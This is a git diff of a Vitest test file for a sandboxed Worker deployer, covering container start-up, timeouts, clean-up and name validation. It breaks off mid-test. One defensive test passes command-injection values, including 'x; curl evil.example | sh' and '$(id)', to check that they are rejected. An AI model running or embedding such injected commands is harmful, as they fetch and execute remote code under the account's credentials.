@@ -2,56 +2,66 @@ import { describe, it, expect, vi } from 'vitest'
 import { SandboxWranglerDeployer, withoutWorkerUrl } from '../deploy/sandbox-deployer.js'
 import { DeployCancelledError } from '../deploy/run-to-end.js'
 import { toBundle } from '@awaitstep/codegen'
+import type { SandboxHandle, SandboxStartOptions } from '../sandbox/handle.js'
 
 interface ExecCall {
   command: string
   cwd?: string
   env?: Record<string, string | undefined>
-  stdin?: string
 }
 
-interface FakeSandbox {
+interface FakeSandbox extends SandboxHandle {
   files: Map<string, string>
   execCalls: ExecCall[]
   destroyed: boolean
-  writeFile(path: string, content: string): Promise<void>
-  exec(
-    command: string,
-    options?: {
-      cwd?: string
-      env?: Record<string, string | undefined>
-      stdin?: string
-      onOutput?: (s: string, d: string) => void
-      stream?: boolean
-    },
-  ): Promise<{ success: boolean; stdout: string; stderr: string; exitCode: number }>
-  destroy(): Promise<void>
+  /** What each `start` was asked for; nothing runs in a sandbox before the first. */
+  starts: SandboxStartOptions[]
+  /** Every call in order, by name. */
+  calls: string[]
 }
 
 function makeFakeSandbox(
   execHandler: (cmd: string) => { success: boolean; stdout?: string; stderr?: string },
 ): FakeSandbox {
+  const unused = async (): Promise<never> => {
+    throw new Error('not used by the deployer')
+  }
   const fake: FakeSandbox = {
     files: new Map(),
     execCalls: [],
     destroyed: false,
+    starts: [],
+    calls: [],
+    async start(options) {
+      fake.calls.push('start')
+      fake.starts.push(options)
+    },
     async writeFile(path, content) {
+      fake.calls.push('writeFile')
       fake.files.set(path, content)
     },
+    async readFile(path) {
+      const content = fake.files.get(path)
+      if (content === undefined) throw new Error(`readFile '${path}': No such file or directory`)
+      return Uint8Array.from(content, (char) => char.charCodeAt(0))
+    },
     async exec(command, options) {
-      fake.execCalls.push({
-        command,
-        cwd: options?.cwd,
-        env: options?.env,
-        stdin: options?.stdin,
-      })
+      fake.calls.push('exec')
+      fake.execCalls.push({ command, cwd: options?.cwd, env: options?.env })
       const r = execHandler(command)
-      if (options?.stream && r.stdout) options.onOutput?.('stdout', r.stdout)
+      if (r.stdout) await options?.onOutput?.('stdout', r.stdout)
       return { success: r.success, stdout: r.stdout ?? '', stderr: r.stderr ?? '', exitCode: 0 }
     },
     async destroy() {
       fake.destroyed = true
     },
+    startProcess: unused,
+    getProcess: unused,
+    listProcesses: unused,
+    killProcess: unused,
+    getProcessLogs: unused,
+    waitForPort: unused,
+    containerFetch: unused,
   }
   return fake
 }
@@ -261,17 +271,7 @@ describe('SandboxWranglerDeployer.build', () => {
       }
       return result
     }
-    const readFile = async (path: string) => {
-      const content = fake.files.get(path)
-      if (content === undefined) return { success: false, content: '' }
-      const binary = path.endsWith('.wasm')
-      return {
-        success: true,
-        content: binary ? btoa(content) : content,
-        encoding: binary ? 'base64' : 'utf-8',
-      }
-    }
-    return Object.assign(fake, { readFile })
+    return fake
   }
 
   const buildOptions = {
@@ -388,8 +388,106 @@ describe('SandboxWranglerDeployer workflow names', () => {
   })
 })
 
-describe('SandboxWranglerDeployer sandbox ids', () => {
-  it('gives each run its own container, within the SDK’s 63-character id limit', async () => {
+describe('SandboxWranglerDeployer containers', () => {
+  const quiet = () => makeFakeSandbox(() => ({ success: true }))
+
+  it('starts each run’s container itself, first, with the time it may go unused', async () => {
+    const sandboxes: FakeSandbox[] = []
+    const deployer = new SandboxWranglerDeployer(
+      () => {
+        sandboxes.push(quiet())
+        return sandboxes.at(-1)!
+      },
+      { inactivityTimeoutMs: 90_000, instance: 'standard-1' },
+    )
+    await deployer.deploy(bundle, baseOptions)
+    await deployer.deleteWorker('awaitstep-my-workflow', baseOptions)
+    // Nothing else starts one, and this is what stops a container whose
+    // run never reached its own clean-up.
+    for (const sandbox of sandboxes) {
+      expect(sandbox.starts).toEqual([{ inactivityTimeoutMs: 90_000, instance: 'standard-1' }])
+      expect(sandbox.calls[0]).toBe('start')
+      expect(sandbox.destroyed).toBe(true)
+    }
+  })
+
+  it('gives a container five minutes unused when nothing says otherwise', async () => {
+    const sandbox = quiet()
+    await new SandboxWranglerDeployer(() => sandbox).deploy(bundle, baseOptions)
+    expect(sandbox.starts).toEqual([{ inactivityTimeoutMs: 5 * 60_000 }])
+  })
+
+  it('destroys a sandbox whose container could not start', async () => {
+    const sandbox = quiet()
+    sandbox.start = async () => {
+      throw new Error('no capacity')
+    }
+    const result = await new SandboxWranglerDeployer(() => sandbox).deploy(bundle, baseOptions)
+    expect(result.success).toBe(false)
+    expect(sandbox.destroyed).toBe(true)
+    expect(sandbox.execCalls).toEqual([])
+  })
+
+  it.each(['x; curl evil.example | sh', 'a b', '$(id)', '', 'a\nb'])(
+    'deletes nothing, and starts no container, for a name that is not a Worker’s (%j)',
+    async (name) => {
+      // The name is part of a command line that runs with the account's token.
+      const sandbox = quiet()
+      const result = await new SandboxWranglerDeployer(() => sandbox).deleteWorker(
+        name,
+        baseOptions,
+      )
+      expect(result).toEqual({ success: false, error: 'Not a Worker name' })
+      expect(sandbox.starts).toEqual([])
+      expect(sandbox.execCalls).toEqual([])
+    },
+  )
+
+  it('asks to try again when no container comes up, in place of the platform’s reason', async () => {
+    const sandbox = quiet()
+    sandbox.start = async () => {
+      throw new Error('Sandbox container could not start: too many running')
+    }
+    const result = await new SandboxWranglerDeployer(() => sandbox).deploy(bundle, baseOptions)
+    expect(result).toEqual({
+      success: false,
+      workerName: 'awaitstep-my-workflow',
+      error:
+        'No container could be started. The install may be at its container limit: try again in a moment.',
+    })
+    expect(sandbox.execCalls).toEqual([])
+  })
+
+  it('says a run the timer stopped took too long, not what the stopped step met', async () => {
+    vi.useFakeTimers()
+    try {
+      const sandbox = quiet()
+      let stop: ((err: Error) => void) | undefined
+      sandbox.exec = async () =>
+        new Promise<never>((_resolve, reject) => {
+          stop = reject
+        })
+      sandbox.destroy = async () => {
+        sandbox.destroyed = true
+        stop?.(new Error('Sandbox container is not running'))
+      }
+      const deployer = new SandboxWranglerDeployer(() => sandbox, { maxDeployMs: 60_000 })
+      const running = deployer.deploy(bundle, {
+        ...baseOptions,
+        dependencies: { 'left-pad': '1.3.0' },
+      })
+      await vi.advanceTimersByTimeAsync(60_000)
+      expect(await running).toEqual({
+        success: false,
+        workerName: 'awaitstep-my-workflow',
+        error: 'Deploy took longer than 60s and was stopped',
+      })
+    } finally {
+      vi.useRealTimers()
+    }
+  })
+
+  it('gives each run its own container, within the platform’s 63-character id limit', async () => {
     const ids: string[] = []
     const deployer = new SandboxWranglerDeployer((id: string) => {
       ids.push(id)
